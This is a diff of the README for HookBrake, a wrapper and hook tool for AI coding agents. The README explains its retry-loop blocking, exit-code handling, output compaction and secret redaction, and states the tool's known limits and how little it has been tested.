 * Retry loop detection compares a fingerprint of the git working tree taken after each call with the one taken before the next. A command repeated 3 times with no change in between (default `max_identical_retries = 3`) is blocked when the earlier runs failed or their result is unknown (see the next bullet for exit-0 runs), and a command's own output (logs, junit or coverage reports, `__pycache__`, `*.pyc`, `.pytest_cache` and similar) does not count as a change. Any edit or new file between calls resets the count. Limits: changes to git-ignored files (installed dependencies, `.env`, `node_modules`) are not seen, so a loop that only changes those is still blocked as unchanged; in a non-git directory files over 256 KB are tracked by size and mtime only, so an edit that keeps both goes unseen, and in a git repo an edit to a tracked file that keeps both its size and its mtime can go unseen because git status itself may not report it (a same-size edit within the same timestamp, for example a script that rewrites a file instantly), so a loop whose only change is such an edit is still blocked, and a project over the caps gets no loop protection at all; outside a git repo a bounded file fingerprint is used instead (up to 5000 files, 20 MB of small-file content and about 1 second, skipping `.git`, `node_modules`, virtualenvs and generated caches), and when a cap is exceeded or `git status` fails or times out, the state is treated as unknown and the loop is not blocked. To clear a false block, change a tracked or untracked file, or run `hookbrake wrap` with a different `--session`.
 * `hookbrake wrap` exit codes (tested on Linux only): the wrapped command's own code is passed through; 127 means the command was not found after every PATH directory could be searched, 126 means it exists but could not be started or that a PATH directory was not accessible so existence could not be checked, and a command killed by a signal exits 128 plus the signal number. On Windows the status value is passed through unchanged and not interpreted; that is not verified. An exit code of 2 from a wrapped command looks the same as a HookBrake block.
 * Exit status and the loop breaker: only `hookbrake wrap` sees a command's exit status. A run that exits 0 ends the failure streak, so re-running a passing test, or polling a service, is not blocked at the 3rd call, and any identical streak in an unchanged tree stops at the 20th call (or at `max_identical_retries` when you set it higher). Native hooks do not provide a verified exit status, so a native-hook session keeps the 3-call limit for every command. The breaker trusts exit 0: a command that prints an error but exits 0 (`pytest || true`, a script that swallows a failure) counts as a success, and a command that exits 0 while changing something outside the working tree (a deploy, an API call, a database write) can repeat up to the 20-call cap. Outcomes are matched to the exact recorded call, so overlapping runs of the same command do not mix up results.
 * Polling: identical read-only git inspection commands and a short list of read-only status commands (`gh run|pr|issue view|list|checks|status`, `kubectl get|describe`, `docker ps|images|compose ps`, with only listed flags) are blocked on the 20th identical call in a row. Add your own with `readonly_poll_commands` in the global config (ignored in repo config). Not measured on real sessions.
-* The advisory MCP server (`hookbrake mcp`) only answers check and redact requests; it does not enforce anything. **It does not compact tool output and does not stop retry loops.** Those need `hookbrake wrap` (the path exercised in the pilot runs) or a hook adapter; a hook adapter can replace tool output only where the host tool's hook interface supports that, which is not confirmed in live sessions. An agent that has only the MCP server attached gets none of the output compaction or retry-block behaviour, so do not use it to measure token savings.
-* The retry-loop, compaction and redaction behaviour described above is design intent covered by the unit tests and a synthetic behaviour matrix in `tests/`, not a measured result on real sessions. It has been exercised only in offline tests and small toy fixtures, including a single toy Codex run, not across all clients or real projects, and no savings figure from those runs applies generally.
-* The hook adapters follow each tool's documented hook format but have not been run in live Claude Code or Gemini CLI sessions by the maintainers, and the Cursor hook adapter did not fire in the one toy cursor-agent CLI 2026.11.22 test (see the table), and `hookbrake wrap` was run in only one toy Codex CLI session (retry block and a fix after it behaved as designed; the MCP check there was prompt-constrained), and hook behaviour can differ between tool versions (for example, hooks may not fire for subagent tool calls in some Claude Code versions).
+* The advisory MCP server (`hookbrake mcp`) only answers check, redact and retrieve requests; it does not enforce anything, and it has no session history, so it can never predict a retry-loop block. **It does not compact tool output and does not stop retry loops.** Those need `hookbrake wrap` (the path exercised in the pilot runs) or a hook adapter; a hook adapter can replace tool output only where the host tool's hook interface supports that, which is not confirmed in live sessions. An agent that has only the MCP server attached gets none of the output compaction or retry-block behaviour, so do not use it to measure token savings.
+* Behaviour is pinned by the test suite and a synthetic behaviour matrix in `tests/`. The measured result on real tasks is the five-task comparison at the top of this page; the other runs behind it are offline fixtures and toy sessions, and no savings figure from those applies generally.
+* The adapters follow each tool's documented hook format. Which ones have been run in a live session, and what that covered, is in [docs/support-matrix.md](https://github.com/appu2712/hookbrake/blob/main/docs/support-matrix.md). Hook behaviour can differ between tool versions (for example, hooks may not fire for subagent tool calls in some Claude Code versions).
 * Failure detail in compaction is a heuristic. For pytest failures it keeps each failing source statement whole, the expected value, and the first and last lines of the nested actual report, within the size cap above. With 5 or more competing failures part of the nested actual output can still be cut (the output says so); with 4 or more distinct first error lines, failures that differ only in the failing statement can be hidden; grouping by first error line does not prove a shared root cause. The failing-file inventory reads only pytest-style `FAILED path::test` lines and counts distinct test ids per file; other formats get no inventory, and it never lists every id. Each failing call prints roughly twice as many tokens as the earlier, tighter version (about 1,650 against about 750 on one 9,489-character artifact), and whether the extra detail changes task results is not shown.
 * Under `strict_policy` the generic secret rule also covers quoted key/value pairs such as `{"api_key": "..."}` or `{'password': '...'}` when the key name contains password, secret, token, api key, private key or access key and the value is 8 or more characters (a quoted value is redacted whole, including spaces, other punctuation, escaped quotes and real line breaks, when its closing quote is within 20,000 characters; if the closing quote is missing or farther away, everything after the opening quote to the end of the output is replaced, so a legitimate rest of the output can be lost; an unquoted value is redacted up to the next space, quote, comma, semicolon or closing bracket). A raw apostrophe inside a single-quoted value that is not escaped (`'abc'def'`) ends the value there, and the text after it is not redacted. One level of JSON escaped inside a JSON string (`{\"password\": \"...\"}`) is covered; two or more levels are not. It does not cover values in arrays, keys whose name has no such word, secrets split across tokens, or short values (under 8 characters), and it can redact a bare number under such a key. Default mode still redacts only the listed provider formats. This is pattern matching, not complete secret detection.
 * Strict-mode assignment redaction runs in time linear in the text, and its cost depends on the text. In synthetic tests on one Linux development machine (200,000 characters, about 5 s per MB at worst, no promise for other hardware), text with a keyword (password, secret, token, ...) after long dotted or dashed name prefixes dropped from about 2.9 s to 0.14 s, while keyword-dense text such as repeated `PASSWORD ` ran about 2 to 5 times slower than before (0.16 s to 0.41 s) and pytest-like names were unchanged. This is a workload-dependent change, not a universal speedup. Matches were compared with the plain substitution on random and adversarial inputs and were identical.
 * Secrets already in logs, prompts or git history are not removed.
 
 ---
+
+## Project
+
+Security policy: [SECURITY.md](https://github.com/appu2712/hookbrake/blob/main/SECURITY.md). Contributing: [CONTRIBUTING.md](https://github.com/appu2712/hookbrake/blob/main/CONTRIBUTING.md). MCP setup: [docs/mcp-setup.md](https://github.com/appu2712/hookbrake/blob/main/docs/mcp-setup.md).
 
 ## License
 
